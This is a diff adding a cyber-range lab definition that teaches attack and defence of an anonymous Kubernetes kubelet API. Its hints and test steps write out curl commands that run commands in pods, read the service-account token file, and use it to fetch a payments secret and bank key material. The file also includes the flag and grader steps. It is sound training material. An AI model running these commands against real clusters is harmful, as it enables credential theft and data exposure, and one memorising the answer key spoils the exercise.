@@ -1,0 +1,210 @@
+title: "DevSecOps: Anonymous Kubelet API and Secret Exposure"
+category: web
+difficulty: advanced
+estimated_time: 90
+prerequisites:
+  - web-11-8-kubernetes-security
+# By completion students will be able to:
+learning_outcomes:
+  - Enumerate pods through an unauthenticated kubelet API
+  - Run a command in a pod through the kubelet run endpoint and explain the exposure
+  - Steal a service-account token from a pod and use it against the Kubernetes API
+  - Read a payments secret and pod logs that expose bank key material
+  - Recommend kubelet authentication and authorization, NetworkPolicy, RBAC, and log-based detection
+mapped_skills:
+  - web_api
+  - identity_access
+  - incident_forensics
+assessment_criteria:
+  - Submit the correct flag.
+  - Pass every automated test step in the lab manifest.
+  - Write an incident note tracing the path from anonymous kubelet access to the payments secret.
+  - Write one detection rule for kubelet run requests and one for service-account secret enumeration.
+analyst_finding_required: true
+learning_concepts:
+  - Kubernetes security
+  - kubelet API
+  - anonymous authentication
+  - service account token
+  - secret management
+  - detection engineering
+competency_tags:
+  - web.kubelet_api
+  - web.kubernetes_secrets
+  - web.service_account_token
+  - forensics.detection
+defensive_skills:
+  - disable_kubelet_anonymous_auth
+  - enable_kubelet_webhook_authorization
+  - restrict_kubelet_port_with_network_policy
+  - least_privilege_runtime
+  - strict_token_validation
+  - avoid_secrets_in_pod_env_and_logs
+  - audit_kubernetes_secrets_enumeration
+evidence_required:
+  - flag
+  - command_output
+  - request_and_response
+  - detection_rule
+  - interpretation
+  - report
+report_questions:
+  - Which request proved the kubelet accepted commands without credentials, and what did it allow on the pod?
+  - How did the stolen service-account token expand access beyond the pod, and which scope was too broad?
+  - What does the evidence not prove about which pods or secrets were read before this session?
+  - Which three kubelet and Kubernetes settings would have blocked this path?
+  - What audit or detection signal would you record before escalating the incident?
+mitre_attack:
+  - tactic: Execution
+    technique: T1610
+    technique_name: Deploy Container
+    detection: Alert on command execution and pod operations sent to kubelet port 10250 from hosts outside the control plane, especially /run/ paths.
+  - tactic: Credential Access
+    technique: T1552.001
+    technique_name: Unsecured Credentials in Files
+    detection: Alert on reads of /var/run/secrets/kubernetes.io/serviceaccount/token and on repeated Kubernetes API secret list or get calls.
+  - tactic: Collection
+    technique: T1005
+    technique_name: Data from Local System
+    detection: Alert on kubelet pod log requests for settlement or payment workloads and on secret reads from non-control-plane sources.
+owner: "OpenCyberRange Curriculum"
+content_version: "1.0.0"
+reviewed_at: "2026-12-23"
+review_status: "authored 2026-12-23; static validation passed; live walkthrough pending"
+description: "An unauthenticated kubelet API answers cluster-wide. Enumerate pods, run commands inside them, steal a service-account token, read a payments secret and pod logs, then write the kubelet settings and detections that close the path."
+visibility: public
+week: 11
+flag: "OCR{k8s_kub3l3t_4n0n_s3cr3ts}"
+tools:
+  - browser
+  - terminal
+  - curl
+scenario: |
+  Trailline runs its payments platform on a small Kubernetes cluster. A code
+  review of the node configuration shows the kubelet has anonymous
+  authentication enabled and authorization mode AlwaysAllow. The payments API
+  pods run with service accounts that can read secrets in their own namespace.
+
+  You are answering a security review question: if an attacker reaches the node
+  network from a compromised database server, what can they do with the kubelet
+  API alone? Enumerate pods, execute a command inside a pod, take its
+  service-account token, and read a payments secret and a settlement pod log.
+  Recover the assessment token and document how to close the path.
+
+  This is a safe, simulated target. The kubelet, pods, and cluster API are
+  emulated in the lab container with fictional training data.
+troubleshooting: "The kubelet and API endpoints share the lab host on port 8080. POST to /run/<namespace>/<pod>/<container>?cmd=<command>; URL-encode spaces in the command. The secrets API needs the service-account token from the mizanpay-api pod as an Authorization: Bearer header."
+defensive_takeaways: "Run the kubelet with --anonymous-auth=false and --authorization-mode=Webhook, and bind its port so only the control plane can reach it using host firewall rules or NetworkPolicy. Give service accounts the narrowest RBAC roles, use short-lived bounded tokens, keep secrets out of environment variables and logs, and alert on /run/ requests, secret enumeration, and pod log access from unexpected hosts."
+difficulty_evidence: "Static walkthrough of the simulated kubelet and API endpoints, service-account tokens, and test steps against the lab definition; live harness walkthrough not recorded; declared difficulty 'advanced' retained as provisional."
+difficulty_evidence_source: validator_and_static_walkthrough
+difficulty_evidence_sample: 1
+difficulty_evidence_quality: provisional
+difficulty_evidence_reviewed_at: "2026-12-23"
+workbook: "wiki/range/webpt/CH_WEB11_AppSec_Pathway/12_Kubelet_Anonymous_API/"
+
+hostnames:
+  - ip_offset: "30"
+    hostname: "k8s02-kubelet.lab"
+    description: "Simulated k8s02 kubelet and cluster API (HTTP 8080)"
+
+topology:
+  nodes:
+    - id: "kubelet"
+      label: "k8s02 kubelet and cluster API"
+      type: "server"
+      ip_offset: "30"
+      ports: [8080]
+      services: ["http"]
+      x: 1
+      y: 1
+
+hints:
+  - text: |
+      Open http://k8s02-kubelet.lab:8080/pods without a token. The kubelet
+      returns every pod on the node, including their namespaces, containers,
+      and service accounts.
+    unlock_after_minutes: 8
+
+  - text: |
+      The kubelet run endpoint accepts POST requests with a cmd query
+      parameter:
+
+      curl -s -X POST \
+        "http://k8s02-kubelet.lab:8080/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=id"
+
+      Run a command inside the mizanpay-api pod to read its service-account
+      token at /var/run/secrets/kubernetes.io/serviceaccount/token.
+    unlock_after_minutes: 20
+
+  - text: |
+      Send the pod token to the cluster API as a bearer token:
+
+      curl -s -H 'Authorization: Bearer <token>' \
+        http://k8s02-kubelet.lab:8080/api/v1/namespaces/payments/secrets
+
+      Then read /api/v1/namespaces/payments/secrets/mizanpay-db.
+    unlock_after_minutes: 35
+
+  - text: |
+      Pod logs are served at /logs/pods/<pod-name>. Check the settlement pod
+      log for bank key material and review /logs/incident for the kubelet
+      audit trail.
+    unlock_after_minutes: 50
+
+test:
+  steps:
+    - name: "Kubelet health endpoint responds"
+      command: "curl -s -o /dev/null -w '%{http_code}' http://{target.kubelet}:8080/health"
+      expect: "200"
+      timeout: 20
+
+    - name: "Anonymous kubelet request lists cluster pods"
+      command: >-
+        curl -s http://{target.kubelet}:8080/pods |
+        grep -o 'settlement-engine-29943015-jrp7r' | head -n 1
+      expect: "settlement-engine-29943015-jrp7r"
+      timeout: 20
+
+    - name: "Anonymous kubelet run endpoint executes a command in a pod"
+      command: >-
+        curl -s -X POST
+        "http://{target.kubelet}:8080/run/kyc/kyc-docs-5c45b567b7-klvf9/kyc?cmd=id" |
+        grep -o 'uid=10001'
+      expect: "uid=10001"
+      timeout: 20
+
+    - name: "The mizanpay-api pod exposes its service-account token"
+      command: >-
+        curl -s -X POST
+        "http://{target.kubelet}:8080/run/payments/mizanpay-api-6d9f7c8b5-x2k4/api?cmd=cat%20/var/run/secrets/kubernetes.io/serviceaccount/token"
+      expect: "sa-mizanpay-api-4b7e9d"
+      timeout: 20
+
+    - name: "The secrets API rejects an anonymous request"
+      command: >-
+        curl -s -o /dev/null -w '%{http_code}'
+        http://{target.kubelet}:8080/api/v1/namespaces/payments/secrets
+      expect: "401"
+      timeout: 20
+
+    - name: "Settlement pod logs expose bank key material"
+      command: >-
+        curl -s http://{target.kubelet}:8080/logs/pods/settlement-engine-29943015-jrp7r |
+        grep -o 'BANK_GATEWAY_KEY'
+      expect: "BANK_GATEWAY_KEY"
+      timeout: 20
+
+    - name: "The incident audit log records kubelet run requests"
+      command: >-
+        curl -s http://{target.kubelet}:8080/logs/incident |
+        grep -o '10250/pods' | head -n 1
+      expect: "10250/pods"
+      timeout: 20
+
+    - name: "The stolen service-account token reads the mizanpay-db secret"
+      command: >-
+        curl -s -H 'Authorization: Bearer sa-mizanpay-api-4b7e9d'
+        http://{target.kubelet}:8080/api/v1/namespaces/payments/secrets/mizanpay-db |
+        grep -o 'OCR{[^}]*}'
+      expect: "OCR{k8s_kub3l3t_4n0n_s3cr3ts}"
+      timeout: 20
